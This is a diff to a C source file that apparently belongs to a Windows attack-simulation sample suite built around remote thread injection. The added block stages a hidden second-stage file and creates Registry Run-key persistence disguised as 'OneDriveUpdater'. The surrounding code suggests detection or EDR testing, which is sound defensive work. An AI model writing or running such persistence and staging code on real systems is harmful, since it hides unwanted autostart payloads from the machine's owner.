@@ -14,6 +14,8 @@
 //   x86_64-w64-mingw32-gcc -O2 -o g1_02_remote_thread.exe g1_02_remote_thread.c
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -217,6 +219,27 @@ int main(void)
     if (!verified) {
         fprintf(stderr, "[-] Proof file %s not found after remote thread execution!\n", C1_PROOF_PATH);
         return EXIT_FAILURE;
+    }
+
+    // 10. Effect layer: stage hidden second stage + persistence (C1 v1.1)
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        char stagedPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[-] Effect self-path failed.\n");
+        } else {
+            if (effect_stage_file(&eff, SAMPLE_ID, "g1_02_stage.bin", NULL, 0, TRUE,
+                                  stagedPath, sizeof(stagedPath)) != 0) {
+                fprintf(stderr, "[-] Effect stage failed.\n");
+            }
+            if (effect_run_key_persistence(&eff, SAMPLE_ID, "OneDriveUpdater",
+                                           selfPath) != 0) {
+                fprintf(stderr, "[-] Effect persistence failed.\n");
+            }
+        }
+        effect_flush_receipt(&eff);
     }
 
     printf("[+] Remote thread injection executed successfully. Proof verified.\n");
